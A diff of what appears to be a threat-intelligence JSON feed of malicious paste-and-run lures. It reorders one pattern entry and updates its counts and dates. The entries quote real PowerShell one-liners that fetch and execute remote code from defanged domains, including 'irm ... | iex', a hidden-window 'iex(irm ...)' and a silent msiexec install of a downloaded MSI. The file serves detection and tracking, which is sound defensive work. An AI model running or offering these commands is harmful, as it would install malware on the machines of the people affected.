@@ -483,20 +483,6 @@
     ]
   },
   {
-    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 2,
-    "FirstSeen": "2026-11-29T22:24:00.070000+00:00",
-    "LastSeen": "2026-12-02T02:55:57.262000+00:00",
-    "ReportIds": [
-      "cmx2eozr80fsg0oml23nt8ndg",
-      "cmx5jafiz08ud0oml03h0a0bg"
-    ],
-    "PayloadExamples": [
-      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
-    ]
-  },
-  {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
     "ReportCount": 2,
@@ -521,6 +507,19 @@
     ],
     "PayloadExamples": [
       "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://stratuta[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit"
+    ]
+  },
+  {
+    "Pattern": "(irm '<URL>' -UserAgent 'WUA/<WUA_ID>' -Headers @{'X-WUA'='<WUA_ID>'})|iex",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-02T02:55:57.262000+00:00",
+    "LastSeen": "2026-12-02T02:55:57.262000+00:00",
+    "ReportIds": [
+      "cmx5jafiz08ud0oml03h0a0bg"
+    ],
+    "PayloadExamples": [
+      "(irm 'https://cosmical2049[.]com/startapv2/f9b9bfb54f8b30ec' -UserAgent 'WUA/b1d0126493' -Headers @{'X-WUA'='b1d0126493'})|iex"
     ]
   },
   {
